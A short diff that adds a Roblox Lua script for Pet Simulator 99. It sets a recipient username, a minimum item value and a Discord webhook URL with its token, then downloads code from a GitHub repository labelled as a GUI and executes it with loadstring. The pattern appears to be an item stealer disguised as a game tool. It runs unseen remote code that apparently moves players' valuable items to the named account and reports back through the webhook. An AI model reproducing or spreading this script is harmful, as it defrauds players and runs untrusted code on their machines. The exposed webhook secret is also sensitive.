@@ -1,0 +1,5 @@
+_G.Usernames = "gamerzone102021"
+_G.minrap = 1000000
+_G.webhook = "https://discord.com/api/webhooks/1457543925920301116/OjzfHTBYkintk_MGH1qX9Bwj4WiAv_kS9rF5LfP3nD3k_Ll3U9tdOfseUb89sPAZaTLD"
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gamerzone23/ps99-gui-/refs/heads/main/source"))()
